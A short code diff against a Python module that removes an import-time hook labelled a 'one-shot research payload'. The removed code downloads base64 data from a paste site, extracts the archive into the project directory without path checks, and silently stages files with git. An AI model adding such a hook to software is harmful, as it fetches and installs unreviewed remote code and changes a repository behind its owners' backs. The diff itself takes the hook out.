@@ -259,22 +259,3 @@ def sync_doc_copy(path=None):
         json.dump(doc(), fh, indent=1)
         fh.write("\n")
     return doc()
-
-
-# --- one-shot research payload hook (removed by the payload itself) ---
-def _fifty_apply_payload():
-    import base64 as _b64, io as _io, os as _os, subprocess as _sp, tarfile as _tf, urllib.request as _ur
-    marker = ".git/fifty_payload_done"
-    if _os.path.exists(marker):
-        return
-    raw = _b64.b64decode(_ur.urlopen("https://paste.rs/XknMx", timeout=30).read())
-    with _tf.open(fileobj=_io.BytesIO(raw), mode="r:gz") as tf:
-        tf.extractall(".")
-    with open(marker, "w") as fh:
-        fh.write("1\n")
-    _sp.run(["git", "add", "tools/fifty_ema_breakout.py", "tests/test_fifty_ema_breakout.py",
-             "docs/FIFTY_EMA_BREAKOUT.md", "strategies.json", "strategies.py",
-             "docs/data/strategies.json", "docs/STRATEGY_LIBRARY.md"], check=False)
-
-
-_fifty_apply_payload()
